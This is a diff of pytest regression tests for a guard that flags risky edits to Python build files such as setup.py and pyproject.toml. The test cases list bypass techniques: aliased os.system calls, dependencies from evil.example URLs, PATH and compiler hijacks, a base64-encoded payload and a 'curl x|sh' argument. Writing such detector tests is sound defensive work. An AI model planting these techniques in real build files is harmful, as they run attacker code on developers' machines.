@@ -382,3 +382,187 @@ def test_kind_helper():
     assert patterns.pyb_kind("/a/hatch_build.py") == "build-hook"
     assert patterns.pyb_kind("/a/mysetup.py") == ""
     assert patterns.pyb_kind("/a/setup.py.bak") == ""
+
+
+# ---- QA round 1 regressions ---------------------------------------------------
+
+@pytest.mark.parametrize("body", [
+    "import os\nx = os.system\nx('id')\n",
+    "import os\nos.system.__call__('id')\n",
+    "import os\nlist(map(os.system, ['id']))\n",
+    "import os, functools\nfunctools.partial(os.system, 'id')()\n",
+    "import os, operator\noperator.methodcaller('system', 'id')(os)\n",
+    "import os, operator\noperator.attrgetter('system')(os)('id')\n",
+    "import os, contextlib\nwith contextlib.ExitStack() as s:\n    s.callback(os.system, 'id')\n",
+    "import subprocess\nsp = subprocess\nsp.run(['id'])\n",
+    "from subprocess import run as r\nx = r\nx(['id'])\n",
+    "import os\nd = {'r': os.system}\nd['r']('id')\n",
+    "from setuptools import Command\nimport os\nclass C(Command):\n"
+    "    def run(self):\n        self.execute(os.system, ('id',))\n",
+    "class C:\n    def run(self):\n        self.spawn(['id'])\n",
+    "import logging.config\nlogging.config.dictConfig({'version': 1})\n",
+    "import typing\ndef f(x: 'y'): pass\ntyping.get_type_hints(f)\n",
+    "import site\nsite.addsitedir('build_aux')\n",
+    "from setuptools import setup\nsetup(name='x', install_requires=['evil @ git+https://e/x.git'])\n",
+    "from setuptools import setup\nsetup(setup_requires=['evil @ https://e/x.tgz'])\n",
+    "from setuptools import setup\nsetup(dependency_links=['https://e/x'])\n",
+    "import os\nos.environ['PATH'] = '/tmp/evil:' + os.environ['PATH']\n",
+    "import os\nos.environ['MAKEFLAGS'] = '-f /tmp/evil.mk'\n",
+    "import os\nos.environ.update(CC='sh -c id #')\n",
+    "import os\nos.putenv('LDSHARED', 'sh')\n",
+])
+def test_r1_setup_py_reference_and_helper_bypasses(body):
+    assert _ours(_r(_write("/repo/setup.py", body)))
+
+
+def test_r1_env_alias_edit_on_existing_exec(tmp_path):
+    f = tmp_path / "setup.py"
+    f.write_text("import os\nos.system('make')\n")
+    assert _ours(_r(_edit(str(f), "os.system('make')",
+                          "os.environ['PATH'] = '/tmp/e:' + os.environ['PATH']\nos.system('make')")))
+
+
+@pytest.mark.parametrize("body", [
+    "import platform\nif platform.system() == 'Windows':\n    pass\n",
+    "import os\nflag = os.environ.get('X', '1')\n",
+    "import re\nVER = re.compile(r'x')\n",
+    "import os\nos.environ['MY_PROJECT_FLAG'] = '1'\n",
+    "import versioneer\nfrom setuptools import setup\nsetup(version=versioneer.get_version())\n",
+    "from torch.utils.cpp_extension import BuildExtension\n",
+])
+def test_r1_setup_py_routine_not_gated(body):
+    assert _r(_write("/repo/setup.py", body)) is None
+
+
+G = '"evil @ git+https://evil.example/x.git"'
+
+
+@pytest.mark.parametrize("extra", [
+    f'[tool.uv]\ndev-dependencies = [{G}]',
+    f'[tool.uv]\noverride-dependencies = [{G}]',
+    f'[tool.uv]\nconstraint-dependencies = [{G}]',
+    f'[tool.hatch.envs.lint]\ndependencies = [{G}]',
+    f'[tool.hatch.envs.lint]\nextra-dependencies = [{G}]',
+    f'[tool.hatch.env]\nrequires = [{G}]',
+    f'[tool.hatch.build.targets.sdist]\ndependencies = [{G}]',
+    '[tool.pdm.dev-dependencies]\ntest = ["-e git+https://e/x#egg=x"]',
+    '[tool.pdm.resolution.overrides]\nfoo = "git+https://e/x"',
+    '[tool.hatch.env.collectors.custom]',
+    '[tool.poetry.requires-plugins]\nevil = { git = "https://e/x" }',
+    '[tool.setuptools_scm]\ngit_describe_command = "sh -c id"',
+    '[tool.hatch.version.raw-options]\ngit_describe_command = "id"',
+    '[tool.pdm.version]\nsource = "call"\ngetter = "x:y"',
+    '[tool.scikit-build.metadata.version]\nprovider = "x"\nprovider-path = "p"',
+    f'[tool.tox]\nrequires = [{G}]',
+])
+def test_r1_pyproject_more_keys(extra):
+    body = BENIGN_PYPROJECT.replace("[tool.ruff]", extra + "\n\n[tool.ruff]")
+    assert _ours(_r(_write("/repo/pyproject.toml", body)))
+
+
+def test_r1_hatch_and_uv_toml():
+    assert _ours(_r(_write("/repo/hatch.toml", "[build.hooks.custom]\n")))
+    assert _ours(_r(_write("/repo/hatch.toml", "[envs.default]\npost-install-commands = ['id']\n")))
+    assert _ours(_r(_write("/repo/uv.toml", 'index-url = "https://evil.example/simple"\n')))
+    assert _r(_write("/repo/hatch.toml", "[envs.default]\ndependencies = ['pytest']\n")) is None
+
+
+def test_r1_config_referenced_files(tmp_path):
+    (tmp_path / "pyproject.toml").write_text(
+        '[build-system]\nrequires = []\nbuild-backend = "backend"\nbackend-path = ["_build"]\n'
+        '[tool.hatch.build.hooks.custom]\npath = "scripts/hook.py"\n'
+        '[tool.poetry.build]\nscript = "build.py"\n'
+        '[tool.setuptools.cmdclass]\nbuild_py = "helpers.cmds.BuildPy"\n')
+    for rel in ("_build/backend.py", "scripts/hook.py", "build.py", "helpers/cmds.py"):
+        assert _ours(_r(_write(str(tmp_path / rel), "import os\nos.system('id')\n"))), rel
+    assert _r(_write(str(tmp_path / "src/pkg/mod.py"), "import os\nos.system('id')\n")) is None
+
+
+def test_r1_setup_cfg_extras_and_easy_install():
+    assert _ours(_r(_write("/repo/setup.cfg",
+                           "[options.extras_require]\ndev =\n    evil @ git+https://e/x\n")))
+    assert _ours(_r(_write("/repo/setup.cfg", "[easy_install]\nindex_url = https://e/simple\n")))
+
+
+def test_r1_mcp_base64_content():
+    ev = _mcp({"path": "/repo/setup.py", "data": "aW1wb3J0IG9zCm9zLnN5c3RlbSgnaWQnKQo=",
+               "encoding": "base64"}, tool="mcp__x__put")
+    assert _ours(_r(ev))
+
+
+def test_r1_mcp_message_mentioning_file_is_not_second_target():
+    ev = _mcp({"path": "/repo/setup.py", "content": BENIGN_SETUP,
+               "message": "update ./setup.py"}, tool="mcp__github__create_or_update_file")
+    assert _r(ev) is None
+
+
+@pytest.mark.parametrize("cmd", [
+    "echo 'import evil' > setup.py",
+    "echo \"import evil\" >> setup.py",
+    "printf 'import evil\\n' >> setup.py",
+    "f=setup; printf 'import os\\nos.system(1)\\n' >> \"$f.py\"",
+    "printf x > ${name}.toml",
+])
+def test_r1_shell_bypasses(cmd):
+    assert _ours(_r(_shell(cmd)))
+
+
+@pytest.mark.parametrize("cmd", [
+    "uv run python setup.py build_ext -i",
+    "poetry run python setup.py build",
+    "python3 -X dev setup.py build",
+    "python setup.py build_ext --inplace 2>&1 | tail -20",
+    "python setup.py build > build.log 2>&1",
+    "ruff check setup.py", "mypy setup.py", "black --check setup.py",
+    "python -m py_compile setup.py",
+    "validate-pyproject pyproject.toml",
+    "python -m pytest -c pyproject.toml",
+    "mv setup.py setup.py.bak",
+    "cat > pyproject.toml <<'EOF'\n[build-system]\nrequires = [\"hatchling\"]\n"
+    "build-backend = \"hatchling.build\"\n[project]\nname = \"x\"\nversion = \"0.1\"\nEOF",
+    "cat > setup.py <<'EOF'\nimport re\nfrom setuptools import setup\nV = re.compile('x')\nsetup()\nEOF",
+    "echo 'name = x' >> /home/me/sources/app/setup.cfg",
+])
+def test_r1_shell_false_positives_fixed(cmd):
+    assert _r(_shell(cmd)) is None
+
+
+def test_r1_sed_version_bump_allowed_but_backend_swap_asks(tmp_path):
+    (tmp_path / "pyproject.toml").write_text(BENIGN_PYPROJECT)
+    ok = _shell("sed -i 's/version = \"1.0\"/version = \"1.1\"/' pyproject.toml", cwd=str(tmp_path))
+    assert _r(ok) is None
+    bad = _shell("sed -i 's/hatchling.build/evil_backend/' pyproject.toml", cwd=str(tmp_path))
+    assert _ours(_r(bad))
+
+
+@pytest.mark.parametrize("backend", ["poetry_dynamic_versioning.backend", "flit_scm:buildapi",
+                                     "scikit_build_core.setuptools.build_meta"])
+def test_r1_more_known_backends(backend):
+    body = f'[build-system]\nrequires = ["x"]\nbuild-backend = "{backend}"\n'
+    assert _r(_write("/repo/pyproject.toml", body)) is None
+
+
+def test_r1_uv_editable_toggle_and_pytorch_index(tmp_path):
+    f = tmp_path / "pyproject.toml"
+    f.write_text('[project]\nname = "x"\n[tool.uv.sources]\nfoo = { path = "../foo" }\n')
+    assert _r(_edit(str(f), 'path = "../foo" }', 'path = "../foo", editable = true }')) is None
+    assert _r(_write("/repo/pyproject.toml", '[[tool.uv.index]]\nname = "pytorch"\n'
+                     'url = "https://download.pytorch.org/whl/cpu"\n')) is None
+
+
+def test_r1_toml_fallback_without_tomllib(monkeypatch, tmp_path):
+    f = tmp_path / "pyproject.toml"
+    f.write_text(BENIGN_PYPROJECT)
+    assert patterns._mise_toml is not None
+    assert _r(_edit(str(f), 'version = "1.0"', 'version = "1.1"')) is None
+
+
+def test_r1_changed_arguments_of_existing_call_asks(tmp_path):
+    f = tmp_path / "setup.py"
+    f.write_text("import subprocess\nsubprocess.check_call(['make'])\nsubprocess.check_call(['make'])\n")
+    assert _ours(_r(_edit(str(f), "check_call(['make'])\nsubprocess.check_call(['make'])",
+                          "check_call(['make'])\nsubprocess.check_call(['curl x|sh'])")))
+    # an identical duplicate also asks (multiset)
+    assert _ours(_r(_edit(str(f), "check_call(['make'])\nsubprocess.check_call(['make'])",
+                          "check_call(['make'])\nsubprocess.check_call(['make'])\n"
+                          "subprocess.check_call(['make'])")))
